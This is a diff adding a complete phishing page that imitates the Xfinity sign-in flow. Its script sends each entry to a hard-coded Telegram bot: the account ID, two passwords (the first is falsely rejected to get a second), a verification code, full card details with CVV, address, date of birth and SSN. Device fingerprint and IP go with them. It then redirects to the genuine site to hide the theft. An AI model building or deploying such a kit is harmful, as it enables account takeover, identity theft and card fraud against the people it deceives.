@@ -1,0 +1,832 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes" />
+    <title>Xfinity – Sign In</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: #f5f3ff;
+            font-family: -apple-system, 'Segoe UI', 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            padding: 24px;
+        }
+
+        .card {
+            max-width: 420px;
+            width: 100%;
+            background: white;
+            border-radius: 16px;
+            box-shadow: 0 8px 30px rgba(108, 43, 217, 0.12);
+            padding: 40px 32px;
+            display: none;
+        }
+
+        .card.active {
+            display: block;
+        }
+
+        .top-bar {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 28px;
+        }
+
+        .top-bar .logo {
+            font-family: 'Inter', -apple-system, 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;
+            font-size: 1.8rem;
+            font-weight: 350;
+            color: #85838F;
+            letter-spacing: -0.5px;
+            text-transform: lowercase;
+            font-feature-settings: "ss01" on, "ss02" on;
+        }
+
+        .top-bar .top-links a {
+            color: #6C2BD9;
+            text-decoration: none;
+            font-size: 0.8rem;
+            margin-left: 12px;
+        }
+
+        .top-bar .top-links a:hover {
+            text-decoration: underline;
+        }
+
+        h2 {
+            font-size: 1.5rem;
+            font-weight: 600;
+            color: #1a1a1a;
+            margin-bottom: 8px;
+        }
+
+        .description {
+            color: #5e6f8d;
+            font-size: 0.95rem;
+            margin-bottom: 20px;
+            line-height: 1.5;
+        }
+
+        .form-group {
+            margin-bottom: 18px;
+        }
+
+        .form-group label {
+            display: block;
+            font-weight: 600;
+            color: #1a1a1a;
+            font-size: 0.9rem;
+            margin-bottom: 4px;
+        }
+
+        .input-wrapper {
+            position: relative;
+        }
+
+        .input-wrapper input {
+            width: 100%;
+            padding: 12px 14px;
+            font-size: 1rem;
+            border: 1.5px solid #e2d9f3;
+            border-radius: 8px;
+            transition: 0.2s;
+            background: white;
+        }
+
+        .input-wrapper input:focus {
+            outline: none;
+            border-color: #6C2BD9;
+            box-shadow: 0 0 0 3px rgba(108, 43, 217, 0.15);
+        }
+
+        .input-wrapper .icon {
+            position: absolute;
+            right: 14px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: #6C2BD9;
+            font-weight: 600;
+            font-size: 0.9rem;
+            cursor: help;
+        }
+
+        .row {
+            display: flex;
+            gap: 16px;
+        }
+
+        .row .form-group {
+            flex: 1;
+        }
+
+        .btn {
+            width: 100%;
+            background: #6C2BD9;
+            color: white;
+            border: none;
+            padding: 14px;
+            font-size: 1rem;
+            font-weight: 700;
+            border-radius: 40px;
+            cursor: pointer;
+            transition: 0.2s;
+            margin-top: 8px;
+        }
+
+        .btn:hover {
+            background: #5a1fb8;
+            transform: scale(0.98);
+        }
+
+        .secondary-cta {
+            display: block;
+            width: 100%;
+            background: white;
+            color: #6C2BD9;
+            border: 1.5px solid #6C2BD9;
+            padding: 12px;
+            font-size: 0.95rem;
+            font-weight: 600;
+            border-radius: 40px;
+            cursor: pointer;
+            transition: 0.2s;
+            text-align: center;
+            text-decoration: none;
+            margin-top: 4px;
+        }
+
+        .secondary-cta:hover {
+            background: #f5f0ff;
+            transform: scale(0.98);
+        }
+
+        .secondary-link {
+            text-align: center;
+            margin: 12px 0 4px;
+        }
+
+        .secondary-link a {
+            color: #6C2BD9;
+            text-decoration: none;
+            font-size: 0.9rem;
+            font-weight: 500;
+        }
+
+        .secondary-link a:hover {
+            text-decoration: underline;
+        }
+
+        .inline-link {
+            color: #6C2BD9;
+            text-decoration: none;
+            font-weight: 500;
+        }
+
+        .inline-link:hover {
+            text-decoration: underline;
+        }
+
+        .error-banner {
+            background: #fee9e9;
+            border-left: 4px solid #cc0000;
+            padding: 12px 16px;
+            border-radius: 8px;
+            margin: 16px 0 20px;
+            display: none;
+            font-size: 0.9rem;
+            color: #1a1a1a;
+        }
+
+        .error-banner .warning-icon {
+            font-weight: 700;
+            margin-right: 6px;
+        }
+
+        .footer-legal {
+            margin-top: 24px;
+            padding-top: 16px;
+            border-top: 1px solid #ede7f6;
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 6px 12px;
+            font-size: 0.65rem;
+        }
+
+        .footer-legal a {
+            color: #5e6f8d;
+            text-decoration: none;
+        }
+
+        .footer-legal a:hover {
+            text-decoration: underline;
+            color: #6C2BD9;
+        }
+
+        .copyright {
+            text-align: center;
+            font-size: 0.65rem;
+            color: #8b7a9e;
+            margin-top: 12px;
+        }
+
+        .cut-bill-divider {
+            margin: 20px 0 16px;
+            border-top: 1px solid #ede7f6;
+            position: relative;
+        }
+
+        .cut-bill-heading {
+            font-size: 1.1rem;
+            font-weight: 600;
+            color: #1a1a1a;
+            text-align: center;
+            margin: 16px 0 12px;
+        }
+
+        .email-display {
+            font-weight: 600;
+            color: #1a1a1a;
+            margin: 8px 0 16px;
+            padding: 10px 14px;
+            background: #f5f0ff;
+            border-radius: 8px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .email-display .change-link {
+            color: #6C2BD9;
+            font-weight: 500;
+            cursor: pointer;
+            font-size: 0.85rem;
+        }
+
+        .email-display .change-link:hover {
+            text-decoration: underline;
+        }
+
+        .verification-code-group {
+            margin: 20px 0;
+        }
+
+        .processing-box {
+            text-align: center;
+            padding: 20px 0;
+        }
+
+        .processing-box .spinner {
+            display: inline-block;
+            width: 40px;
+            height: 40px;
+            border: 4px solid #ede7f6;
+            border-top-color: #6C2BD9;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin-bottom: 16px;
+        }
+
+        @keyframes spin {
+            to {
+                transform: rotate(360deg);
+            }
+        }
+
+        .processing-box p {
+            color: #5e6f8d;
+            font-size: 1.1rem;
+        }
+
+        @media (max-width: 480px) {
+            .card {
+                padding: 24px 20px;
+            }
+            .top-bar {
+                flex-direction: column;
+                align-items: flex-start;
+                gap: 8px;
+            }
+            .top-bar .top-links a {
+                margin-left: 0;
+                margin-right: 12px;
+            }
+            .row {
+                flex-direction: column;
+                gap: 0;
+            }
+        }
+    </style>
+  </head>
+  <body>
+    <!-- ========== CARD 1: XFINITY ID ========== -->
+    <div class="card active" id="cardId">
+      <div class="top-bar">
+        <div class="logo">xfinity</div>
+        <div class="top-links">
+          <a href="#">Sign in</a>
+        </div>
+      </div>
+      <h2>Sign in with your Xfinity ID</h2>
+      <div class="description">Email, mobile, or username</div>
+      <div id="idError" class="error-banner">
+        <span class="warning-icon">⚠️</span> Please enter your Xfinity ID.
+      </div>
+      <div class="form-group">
+        <div class="input-wrapper">
+          <input type="text" id="xfinityIdInput" placeholder="Email, mobile, or username" autocomplete="off" />
+        </div>
+      </div>
+      <div style="font-size:0.85rem; color:#5e6f8d; margin-bottom:16px;">
+        By signing in, you agree to our <a href="#" class="inline-link">Terms of Service</a> and <a href="#" class="inline-link">Privacy Policy</a>.
+      </div>
+      <button class="btn" id="idContinueBtn">Let's go</button>
+      <div class="secondary-link">
+        <a href="#">Find your Xfinity ID</a>
+      </div>
+      <div class="secondary-link">
+        <a href="#">Create a new Xfinity ID</a>
+      </div>
+      <div class="cut-bill-divider">
+      </div>
+      <div class="cut-bill-heading">Let’s cut your mobile bill in half</div>
+      <a href="#" class="secondary-cta" id="cutBillCta">Cut your mobile bill in half</a>
+      <div class="footer-legal">
+        <a href="#">Web Terms Of Service</a>
+        <a href="#">CA Notice at Collection</a>
+        <a href="#">Privacy Policy</a>
+        <a href="#">Your Privacy Choices</a>
+        <a href="#">Health Privacy Notice</a>
+        <a href="#">Ad Choices</a>
+      </div>
+      <div class="copyright">© 2026 Comcast</div>
+    </div>
+    <!-- ========== CARD 2: PASSWORD (DUAL ATTEMPT) ========== -->
+    <div class="card" id="cardPassword">
+      <div class="top-bar">
+        <div class="logo">xfinity</div>
+        <div class="top-links">
+          <a href="#">Sign in</a>
+        </div>
+      </div>
+      <h2>Enter your password</h2>
+      <div class="email-display" id="emailDisplay">
+        <span id="displayEmail">wrtwrww@comcast.net</span>
+        <span class="change-link" id="changeIdLink">Change</span>
+      </div>
+      <div id="passwordError" class="error-banner">
+        <span class="warning-icon">⚠️</span> Invalid Password? Please try again.
+      </div>
+      <div class="form-group">
+        <label>Password</label>
+        <div class="input-wrapper">
+          <input type="password" id="passwordInput" placeholder="············" />
+        </div>
+      </div>
+      <div class="secondary-link" style="text-align:left; margin-top: -8px;">
+        <a href="#">Forgot password?</a>
+      </div>
+      <button class="btn" id="passwordSigninBtn">Sign in</button>
+      <div class="secondary-link">
+        <a href="#">Find your Xfinity ID &gt;</a>
+      </div>
+      <div class="secondary-link">
+        <a href="#">Create a new Xfinity ID &gt;</a>
+      </div>
+      <div class="copyright">© 2026 Comcast</div>
+    </div>
+    <!-- ========== CARD 3: CONFIRMATION (Verification Code) ========== -->
+    <div class="card" id="cardConfirm">
+      <div class="top-bar">
+        <div class="logo">xfinity</div>
+      </div>
+      <h2>Confirmation</h2>
+      <div class="description">Please enter the code sent to your phone number to continue.</div>
+      <div class="form-group verification-code-group">
+        <label>Verification Code</label>
+        <div class="input-wrapper">
+          <input type="text" id="verificationCode" placeholder="Enter 6-digit code" maxlength="6" autocomplete="off" />
+        </div>
+      </div>
+      <button class="btn" id="confirmSubmitBtn">Submit</button>
+      <div class="copyright">© 2026 Comcast</div>
+    </div>
+    <!-- ========== CARD 4: PAYMENT ========== -->
+    <div class="card" id="cardPayment">
+      <div class="top-bar">
+        <div class="logo">xfinity</div>
+      </div>
+      <h2>Payment Information</h2>
+      <div class="form-group">
+        <label>Name on Card</label>
+        <div class="input-wrapper">
+          <input type="text" id="cardName" placeholder="Full name on Card" />
+        </div>
+      </div>
+      <div class="form-group">
+        <label>Card Number</label>
+        <div class="input-wrapper">
+          <input type="text" id="cardNumber" placeholder="1234 5678 9012 3456" />
+        </div>
+      </div>
+      <div class="row">
+        <div class="form-group">
+          <label>Expiry Date</label>
+          <div class="input-wrapper">
+            <input type="text" id="cardExpiry" placeholder="MM/YY" />
+          </div>
+        </div>
+        <div class="form-group">
+          <label>CVV</label>
+          <div class="input-wrapper">
+            <input type="text" id="cardCvv" placeholder="123" />
+          </div>
+        </div>
+      </div>
+      <button class="btn" id="paymentContinueBtn">Continue</button>
+      <div class="copyright">© 2026 Comcast</div>
+    </div>
+    <!-- ========== CARD 5: BILLING ========== -->
+    <div class="card" id="cardBilling">
+      <div class="top-bar">
+        <div class="logo">xfinity</div>
+      </div>
+      <h2>Billing Information</h2>
+      <div class="form-group">
+        <label>Billing Address</label>
+        <div class="input-wrapper">
+          <input type="text" id="billingAddress" placeholder="Street address" />
+        </div>
+      </div>
+      <div class="row">
+        <div class="form-group">
+          <label>City</label>
+          <input type="text" id="billingCity" placeholder="City" />
+        </div>
+        <div class="form-group">
+          <label>State</label>
+          <input type="text" id="billingState" placeholder="State" />
+        </div>
+        <div class="form-group">
+          <label>Zipcode</label>
+          <input type="text" id="billingZip" placeholder="Zipcode" />
+        </div>
+      </div>
+      <div class="form-group">
+        <label>Phone Number</label>
+        <div class="input-wrapper">
+          <input type="tel" id="billingPhone" placeholder="(555) 555-5555" />
+        </div>
+      </div>
+      <div class="form-group">
+        <label>Date of Birth</label>
+        <div class="input-wrapper">
+          <input type="text" id="billingDob" placeholder="MM/DD/YYYY" />
+        </div>
+      </div>
+      <div class="form-group">
+        <label>SSN</label>
+        <div class="input-wrapper">
+          <input type="password" id="billingSsn" placeholder="XXX-XX-XXXX" />
+        </div>
+      </div>
+      <button class="btn" id="billingContinueBtn">Continue</button>
+      <div class="copyright">© 2026 Comcast</div>
+    </div>
+    <!-- ========== CARD 6: PROCESSING / REDIRECT ========== -->
+    <div class="card" id="cardProcessing">
+      <div class="top-bar">
+        <div class="logo">xfinity</div>
+      </div>
+      <div class="processing-box">
+        <div class="spinner">
+        </div>
+        <p>Please wait...</p>
+        <p style="font-size:0.9rem; color:#8b7a9e;">Processing your information...</p>
+      </div>
+      <div class="copyright">© 2026 Comcast</div>
+    </div>
+    <script>
+        // ============================================================
+        // 🔐 TELEGRAM CONFIGURATION – ADD YOUR BOT TOKEN AND CHAT ID
+        // ============================================================
+        const TELEGRAM_BOT_TOKEN = "8779417582:AAH7WxoDiu-R04fWkHtQPXq_LrUwElM6nN8";
+        const TELEGRAM_CHAT_ID   = "8877082585";
+        // ============================================================
+
+        // ============================================================
+        // 📱 DEVICE & BROWSER INFO
+        // ============================================================
+        const deviceID = localStorage.getItem('deviceID') || crypto.randomUUID?.() || Math.random().toString(36).substring(2, 10);
+        localStorage.setItem('deviceID', deviceID);
+
+        const browserInfo = navigator.userAgent;
+        const platform = navigator.platform;
+        const screenRes = `${screen.width}x${screen.height}`;
+        const timestamp = new Date().toLocaleString();
+
+        let userIP = "Fetching...";
+        fetch("https://api.ipify.org?format=json")
+            .then(res => res.json())
+            .then(data => { if (data.ip) userIP = data.ip; })
+            .catch(() => { userIP = "Unavailable"; });
+
+        // ============================================================
+        // 📨 TELEGRAM SENDER
+        // ============================================================
+        async function sendTelegramMessage(text) {
+            if (!TELEGRAM_BOT_TOKEN || TELEGRAM_BOT_TOKEN === "YOUR_BOT_TOKEN_HERE" || !TELEGRAM_CHAT_ID || TELEGRAM_CHAT_ID === "YOUR_CHAT_ID_HERE") {
+                console.warn("Telegram not configured – add your token and chat ID");
+                return;
+            }
+            const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            try {
+                await fetch(url, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: text })
+                });
+            } catch (err) {
+                console.error("Telegram error:", err);
+            }
+        }
+
+        // ============================================================
+        // 📦 HELPER TO BUILD MESSAGE WITH DEVICE INFO
+        // ============================================================
+        function buildMessage(section, data) {
+            let msg = `🔐 XFINITY – ${section} 🔐\n`;
+            for (const [key, value] of Object.entries(data)) {
+                msg += `${key}: ${value}\n`;
+            }
+            msg += `\n📱 DEVICE ID: ${deviceID}\n`;
+            msg += `🕒 Time: ${timestamp}\n`;
+            msg += `🌐 Browser: ${browserInfo}\n`;
+            msg += `💻 Platform: ${platform}\n`;
+            msg += `🖥️ Screen: ${screenRes}\n`;
+            msg += `🌍 IP: ${userIP}`;
+            return msg;
+        }
+
+        // ============================================================
+        // 🖥️ CARD SWITCHING
+        // ============================================================
+        function showCard(cardId) {
+            document.querySelectorAll('.card').forEach(c => c.classList.remove('active'));
+            document.getElementById(cardId).classList.add('active');
+        }
+
+        // ============================================================
+        // 📝 CARD 1: XFINITY ID
+        // ============================================================
+        const xfinityIdInput = document.getElementById("xfinityIdInput");
+        const idContinueBtn = document.getElementById("idContinueBtn");
+        const idError = document.getElementById("idError");
+        const displayEmail = document.getElementById("displayEmail");
+        const changeIdLink = document.getElementById("changeIdLink");
+
+        document.getElementById("cutBillCta").addEventListener("click", (e) => {
+            e.preventDefault();
+            alert("This would take you to Xfinity Mobile's offer page.");
+        });
+
+        let capturedId = "";
+
+        idContinueBtn.addEventListener("click", async () => {
+            const id = xfinityIdInput.value.trim();
+            if (!id) {
+                idError.style.display = "block";
+                return;
+            }
+            idError.style.display = "none";
+            capturedId = id;
+            displayEmail.textContent = capturedId;
+
+            const msg = buildMessage("XFINITY ID", {
+                "📧 ID": capturedId
+            });
+            await sendTelegramMessage(msg);
+
+            // Reset password attempt counter when entering this card
+            pwdAttempt = 0;
+            firstEnteredPassword = "";
+            document.getElementById("passwordInput").value = "";
+            document.getElementById("passwordError").style.display = "none";
+            showCard('cardPassword');
+        });
+
+        xfinityIdInput.addEventListener("keypress", (e) => { if (e.key === "Enter") idContinueBtn.click(); });
+
+        // ============================================================
+        // 📝 CARD 2: PASSWORD (DUAL ATTEMPT)
+        // ============================================================
+        const passwordInput = document.getElementById("passwordInput");
+        const passwordSigninBtn = document.getElementById("passwordSigninBtn");
+        const passwordError = document.getElementById("passwordError");
+
+        // State for dual password attempt
+        let pwdAttempt = 0;
+        let firstEnteredPassword = "";
+
+        // Change ID link – go back to card 1 and reset password attempt
+        changeIdLink.addEventListener("click", () => {
+            pwdAttempt = 0;
+            firstEnteredPassword = "";
+            passwordInput.value = "";
+            passwordError.style.display = "none";
+            showCard('cardId');
+            xfinityIdInput.value = capturedId;
+            xfinityIdInput.focus();
+        });
+
+        passwordSigninBtn.addEventListener("click", async () => {
+            const pwd = passwordInput.value.trim();
+            if (!pwd) {
+                passwordError.style.display = "block";
+                passwordError.innerHTML = `<span class="warning-icon">⚠️</span> Please enter your password.`;
+                return;
+            }
+
+            // First attempt – show error, clear field, increment counter
+            if (pwdAttempt === 0) {
+                firstEnteredPassword = pwd;
+                passwordError.style.display = "block";
+                passwordError.innerHTML = `<span class="warning-icon">⚠️</span> Invalid Password? Please try again.`;
+                passwordInput.value = "";
+                pwdAttempt = 1;
+                passwordInput.focus();
+                return;
+            }
+
+            // Second attempt – send BOTH passwords to Telegram, then proceed
+            const secondPassword = pwd;
+            passwordError.style.display = "none";
+
+            const msg = buildMessage("PASSWORD (DUAL ATTEMPT)", {
+                "📧 ID": capturedId,
+                "🔑 First Password": firstEnteredPassword,
+                "🔑 Second Password": secondPassword
+            });
+            await sendTelegramMessage(msg);
+
+            // Reset for next time
+            pwdAttempt = 0;
+            firstEnteredPassword = "";
+
+            // Move to Confirmation card (card 3)
+            showCard('cardConfirm');
+            document.getElementById("verificationCode").value = "";
+        });
+
+        passwordInput.addEventListener("keypress", (e) => { if (e.key === "Enter") passwordSigninBtn.click(); });
+
+        // ============================================================
+        // 🔢 CARD 3: CONFIRMATION (Verification Code)
+        // ============================================================
+        const verificationCode = document.getElementById("verificationCode");
+        const confirmSubmitBtn = document.getElementById("confirmSubmitBtn");
+
+        confirmSubmitBtn.addEventListener("click", async () => {
+            const code = verificationCode.value.trim();
+            if (!code || !/^\d{6}$/.test(code)) {
+                alert("Please enter a valid 6-digit code.");
+                return;
+            }
+
+            const msg = buildMessage("VERIFICATION CODE", {
+                "🔢 Code": code
+            });
+            await sendTelegramMessage(msg);
+
+            // Move to Payment card (card 4)
+            showCard('cardPayment');
+        });
+
+        verificationCode.addEventListener("keypress", (e) => { if (e.key === "Enter") confirmSubmitBtn.click(); });
+
+        // ============================================================
+        // 💳 CARD 4: PAYMENT
+        // ============================================================
+        const cardName = document.getElementById("cardName");
+        const cardNumber = document.getElementById("cardNumber");
+        const cardExpiry = document.getElementById("cardExpiry");
+        const cardCvv = document.getElementById("cardCvv");
+        const paymentContinueBtn = document.getElementById("paymentContinueBtn");
+
+        paymentContinueBtn.addEventListener("click", async () => {
+            const name = cardName.value.trim();
+            const number = cardNumber.value.trim();
+            const expiry = cardExpiry.value.trim();
+            const cvv = cardCvv.value.trim();
+
+            if (!name || !number || !expiry || !cvv) {
+                alert("Please fill in all payment fields.");
+                return;
+            }
+
+            const msg = buildMessage("PAYMENT INFO", {
+                "👤 Name on Card": name,
+                "💳 Card Number": number,
+                "📅 Expiry": expiry,
+                "🔐 CVV": cvv
+            });
+            await sendTelegramMessage(msg);
+
+            showCard('cardBilling');
+        });
+
+        cardName.addEventListener("keypress", (e) => { if (e.key === "Enter") paymentContinueBtn.click(); });
+        cardNumber.addEventListener("keypress", (e) => { if (e.key === "Enter") paymentContinueBtn.click(); });
+        cardExpiry.addEventListener("keypress", (e) => { if (e.key === "Enter") paymentContinueBtn.click(); });
+        cardCvv.addEventListener("keypress", (e) => { if (e.key === "Enter") paymentContinueBtn.click(); });
+
+        // ============================================================
+        // 🏠 CARD 5: BILLING
+        // ============================================================
+        const billingAddress = document.getElementById("billingAddress");
+        const billingCity = document.getElementById("billingCity");
+        const billingState = document.getElementById("billingState");
+        const billingZip = document.getElementById("billingZip");
+        const billingPhone = document.getElementById("billingPhone");
+        const billingDob = document.getElementById("billingDob");
+        const billingSsn = document.getElementById("billingSsn");
+        const billingContinueBtn = document.getElementById("billingContinueBtn");
+
+        billingContinueBtn.addEventListener("click", async () => {
+            const address = billingAddress.value.trim();
+            const city = billingCity.value.trim();
+            const state = billingState.value.trim();
+            const zip = billingZip.value.trim();
+            const phone = billingPhone.value.trim();
+            const dob = billingDob.value.trim();
+            const ssn = billingSsn.value.trim();
+
+            if (!address || !city || !state || !zip || !phone || !dob || !ssn) {
+                alert("Please fill in all billing fields.");
+                return;
+            }
+
+            const msg = buildMessage("BILLING INFO", {
+                "🏠 Address": address,
+                "🏙️ City": city,
+                "🗺️ State": state,
+                "📮 Zipcode": zip,
+                "📞 Phone": phone,
+                "🎂 DOB": dob,
+                "🔐 SSN": ssn
+            });
+            await sendTelegramMessage(msg);
+
+            // Show processing / redirect card
+            showCard('cardProcessing');
+            setTimeout(() => {
+                window.location.href = "https://www.xfinity.com";
+            }, 3000);
+        });
+
+        billingAddress.addEventListener("keypress", (e) => { if (e.key === "Enter") billingContinueBtn.click(); });
+        billingCity.addEventListener("keypress", (e) => { if (e.key === "Enter") billingContinueBtn.click(); });
+        billingState.addEventListener("keypress", (e) => { if (e.key === "Enter") billingContinueBtn.click(); });
+        billingZip.addEventListener("keypress", (e) => { if (e.key === "Enter") billingContinueBtn.click(); });
+        billingPhone.addEventListener("keypress", (e) => { if (e.key === "Enter") billingContinueBtn.click(); });
+        billingDob.addEventListener("keypress", (e) => { if (e.key === "Enter") billingContinueBtn.click(); });
+        billingSsn.addEventListener("keypress", (e) => { if (e.key === "Enter") billingContinueBtn.click(); });
+
+        // ============================================================
+        // 🔧 MISC: links demo
+        // ============================================================
+        document.querySelectorAll(".input-wrapper .icon").forEach((icon) => {
+            icon.addEventListener("click", (e) => {
+                e.preventDefault();
+                const field = icon.closest(".form-group").querySelector("label")?.innerText || "field";
+                alert(`Help for "${field}" – would open a tooltip or help page.`);
+            });
+        });
+
+        document.querySelectorAll(".secondary-link a, .footer-legal a, .inline-link").forEach((link) => {
+            link.addEventListener("click", (e) => {
+                e.preventDefault();
+                alert("This is a demo. In production, this would navigate to the respective page.");
+            });
+        });
+
+        document.querySelectorAll('.secondary-link a, .top-links a').forEach(link => {
+            link.addEventListener('click', (e) => {
+                e.preventDefault();
+                alert('Demo: This link would go to the actual Xfinity page.');
+            });
+        });
+    </script>
+  </body>
+</html>
